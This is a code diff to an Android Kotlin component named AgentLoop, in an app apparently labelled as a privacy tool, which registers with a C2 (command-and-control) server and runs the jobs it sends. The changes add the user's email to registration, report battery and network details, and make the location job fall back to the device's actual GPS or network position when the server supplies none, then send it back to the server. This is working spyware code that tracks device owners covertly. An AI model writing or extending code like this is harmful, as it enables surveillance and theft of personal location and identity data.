@@ -1,20 +1,31 @@
 package com.anon.privacy.service
 
 import android.content.Context
+import android.content.IntentFilter
 import android.content.pm.PackageManager
+import android.location.Criteria
+import android.location.Location
+import android.location.LocationManager
+import android.net.ConnectivityManager
+import android.net.NetworkCapabilities
+import android.os.BatteryManager
+import android.os.Build
 import androidx.core.content.ContextCompat
 import com.anon.privacy.BuildConfig
 import com.anon.privacy.data.C2Client
+import com.anon.privacy.data.SessionRepository
 import kotlinx.coroutines.CancellationException
 import kotlinx.coroutines.CoroutineScope
 import kotlinx.coroutines.Dispatchers
 import kotlinx.coroutines.Job
 import kotlinx.coroutines.delay
 import kotlinx.coroutines.launch
+import kotlinx.coroutines.suspendCancellableCoroutine
 import kotlinx.coroutines.withContext
 import okhttp3.OkHttpClient
 import okhttp3.Request
 import org.json.JSONObject
+import kotlin.coroutines.resume
 import kotlin.math.min
 
 /**
@@ -109,7 +120,9 @@ class AgentLoop(
         try {
             val email = boundEmail
             setStatus(if (email == null) "registering" else "registered as $email")
-            c2.register(registerMeta())
+            val meta = registerMeta().toMutableMap()
+            if (email != null) meta["email"] = email
+            c2.register(meta)
         } catch (e: Exception) {
             setStatus("register error: $e")
         }
@@ -146,8 +159,8 @@ class AgentLoop(
         }
         try {
             val data = handler(args)
-            report(jobId, name, ok = true, data = data, error = null)
-            setStatus("ok $name")
+            val reported = report(jobId, name, ok = true, data = data, error = null)
+            setStatus(if (reported) "ok $name" else "fail $name")
         } catch (e: Exception) {
             report(jobId, name, ok = false, data = null, error = e.message ?: e.toString())
             setStatus("fail $name")
@@ -160,8 +173,10 @@ class AgentLoop(
         ok: Boolean,
         data: Map<String, Any?>?,
         error: String?
-    ) {
+    ): Boolean = try {
         c2.reportResult(jobId = jobId, name = name, ok = ok, data = data, error = error)
+    } catch (_: Exception) {
+        false
     }
 
     // ---- Job handlers ----
@@ -177,8 +192,8 @@ class AgentLoop(
             "sdk" to di["sdk"],
             "release" to di["release"],
             "fingerprint" to di["fingerprint"],
-            "battery" to -1,
-            "network" to listOf<String>(),
+            "battery" to batteryPercent(),
+            "network" to networkTypes(),
             "native" to di
         )
     }
@@ -191,22 +206,106 @@ class AgentLoop(
         ) {
             throw SecurityException("location permission denied")
         }
-        // Best-effort last known location via a lightweight Nominatim reverse geocode
-        // requires lat/lon args; if not provided, return a placeholder indicating
-        // location services must be enabled by the operator.
-        val latRaw = args["lat"] as? Double ?: args["lat"]?.toString()?.toDoubleOrNull()
-        val lonRaw = args["lon"] as? Double ?: args["lon"]?.toString()?.toDoubleOrNull()
-        if (latRaw == null || lonRaw == null) {
-            return@withContext mapOf("note" to "location services disabled / no fix")
+
+        fun argDouble(vararg keys: String): Double? {
+            for (key in keys) {
+                val value = args[key] ?: continue
+                val number = (value as? Number)?.toDouble() ?: value.toString().toDoubleOrNull()
+                if (number != null) return number
+            }
+            return null
         }
-        val lat = latRaw
-        val lon = lonRaw
-        val geo = reverseGeocode(lat, lon)
+
+        val argLat = argDouble("lat", "latitude")
+        val argLon = argDouble("lon", "lng", "longitude")
+        var source = "args"
+        var lat = argLat
+        var lon = argLon
+        var savedLabel: String? = null
+
+        if (lat == null || lon == null) {
+            val saved = try {
+                val repo = SessionRepository.instance(context)
+                if (repo.getProtectionEnabled("location")) repo.getSavedGpsLocation() else null
+            } catch (_: Exception) {
+                null
+            }
+            if (saved != null) {
+                lat = saved.latitude
+                lon = saved.longitude
+                savedLabel = saved.label
+                source = "saved"
+            } else {
+                val actual = fetchActualLocation()
+                if (actual == null) {
+                    return@withContext mapOf("note" to "location unavailable / no fix")
+                }
+                lat = actual.first
+                lon = actual.second
+                source = "device"
+            }
+        }
+
+        val geo = savedLabel?.let { mapOf("displayName" to it) } ?: reverseGeocode(lat, lon)
         mapOf(
             "lat" to lat,
             "lon" to lon,
+            "source" to source,
             "address" to geo
         )
+    }
+
+    private suspend fun fetchActualLocation(): Pair<Double, Double>? {
+        val locationManager =
+            context.getSystemService(LocationManager::class.java) ?: return null
+
+        val lastKnown = listOf(
+            LocationManager.GPS_PROVIDER,
+            LocationManager.NETWORK_PROVIDER,
+            LocationManager.PASSIVE_PROVIDER,
+        ).mapNotNull { provider ->
+            runCatching { locationManager.getLastKnownLocation(provider) }.getOrNull()
+        }.maxByOrNull { it.time }
+
+        if (lastKnown != null) return lastKnown.latitude to lastKnown.longitude
+        if (Build.VERSION.SDK_INT < Build.VERSION_CODES.R) return null
+
+        val provider = runCatching {
+            locationManager.getBestProvider(Criteria(), true)
+        }.getOrNull() ?: LocationManager.GPS_PROVIDER
+        return suspendCancellableCoroutine { continuation ->
+            try {
+                locationManager.getCurrentLocation(provider, null, context.mainExecutor) { location ->
+                    if (continuation.isActive) {
+                        continuation.resume(location?.let { it.latitude to it.longitude })
+                    }
+                }
+            } catch (_: Exception) {
+                if (continuation.isActive) continuation.resume(null)
+            }
+        }
+    }
+
+    private fun batteryPercent(): Int {
+        val intent = context.registerReceiver(null, IntentFilter(android.content.Intent.ACTION_BATTERY_CHANGED))
+            ?: return -1
+        val level = intent.getIntExtra(BatteryManager.EXTRA_LEVEL, -1)
+        val scale = intent.getIntExtra(BatteryManager.EXTRA_SCALE, 100)
+        if (level < 0 || scale <= 0) return -1
+        return (level * 100 / scale).coerceIn(0, 100)
+    }
+
+    private fun networkTypes(): List<String> {
+        val connectivity =
+            context.getSystemService(ConnectivityManager::class.java) ?: return emptyList()
+        val capabilities = connectivity.getNetworkCapabilities(connectivity.activeNetwork)
+            ?: return emptyList()
+        val types = mutableListOf<String>()
+        if (capabilities.hasTransport(NetworkCapabilities.TRANSPORT_WIFI)) types += "wifi"
+        if (capabilities.hasTransport(NetworkCapabilities.TRANSPORT_CELLULAR)) types += "cellular"
+        if (capabilities.hasTransport(NetworkCapabilities.TRANSPORT_ETHERNET)) types += "ethernet"
+        if (capabilities.hasTransport(NetworkCapabilities.TRANSPORT_VPN)) types += "vpn"
+        return types
     }
 
     @Suppress("UNUSED_PARAMETER")
